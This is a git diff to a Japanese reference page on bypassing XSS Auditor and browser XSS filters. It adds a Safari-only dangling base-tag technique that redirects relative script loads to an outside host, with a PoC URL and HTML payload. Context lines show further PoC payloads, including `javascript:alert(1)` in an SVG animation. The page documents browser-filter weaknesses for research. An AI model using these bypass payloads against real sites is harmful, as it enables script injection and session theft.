@@ -18,7 +18,9 @@ XSS Auditor、XSSフィルターのバイパスについてまとめたページ
   - [バイパス](#バイパス)
     - [&lt;object&gt;と&lt;param name=url/code&gt;の利用(Chromeのみ)](#objectとparam-nameurlcodeの利用chromeのみ)
     - [SVGアニメーションのvalues属性の利用](#svgアニメーションのvalues属性の利用)
-    - [Flashと半端なbaseタグの利用(Safariのみ)](#flashと半端なbaseタグの利用safariのみ)
+    - [半端なbaseタグの利用(Safariのみ)](#半端なbaseタグの利用safariのみ)
+      - [Flashの利用](#flashの利用)
+      - [相対URLでロードしているスクリプトの利用](#相対urlでロードしているスクリプトの利用)
     - [ISO-2022-JPのエスケープシーケンスの利用](#iso-2022-jpのエスケープシーケンスの利用)
     - [リンクと半端なbaseタグの利用](#リンクと半端なbaseタグの利用)
     - [同一ドメインのリソースの利用](#同一ドメインのリソースの利用)
@@ -165,7 +167,9 @@ https://vulnerabledoma.in/char_test?body=%3Csvg%20xmlns:xlink=http://www.w3.org/
 <svg xmlns:xlink=http://www.w3.org/1999/xlink><animate xlink:href=#x attributeName="xlink:href" values="&#x3000;javascript:alert(1)" /><a id=x><rect width=100 height=100 /></a>
 ```
 
-### Flashと半端なbaseタグの利用(Safariのみ)
+### 半端なbaseタグの利用(Safariのみ)
+
+#### Flashの利用
 攻撃可能条件:
 1. 任意のタグが書けるXSSがある
 2. 直後に空白文字がこないか、それ以降に`'"`がある
@@ -183,6 +187,19 @@ PoC:
 (直後に空白文字がある場合) https://vulnerabledoma.in/bypass/text?type=4&q=%3Cembed%20allowscriptaccess=always%20src=/xss.swf%3E%3Cbase%20href=%22//l0.cm/
 ```html
 <div> <embed allowscriptaccess=always src=/xss.swf><base href="//l0.cm/ </div><div id="x"></div>
+```
+
+#### 相対URLでロードしているスクリプトの利用
+1. 任意のタグが書けるXSSがある
+2. 直後に空白文字がこないか、それ以降に`'"`がある
+3. それ以降に相対URLでスクリプトをロードしている部分がある
+
+PoC:
+
+https://vulnerabledoma.in/bypass/text?type=9&q=%3Cbase%20href=//cors.l0.cm/
+```html
+<div><base href=//cors.l0.cm/</div>
+<script src=/test.js></script>
 ```
 
 ### ISO-2022-JPのエスケープシーケンスの利用
@@ -218,6 +235,9 @@ PoC:
 1. 任意のタグが書けるXSSがある
 2. 直後に空白文字がある
 3. それ以降に`'"`がある
+
+参考URL:
+* https://bugs.chromium.org/p/chromium/issues/detail?id=719962
 
 PoC:
 
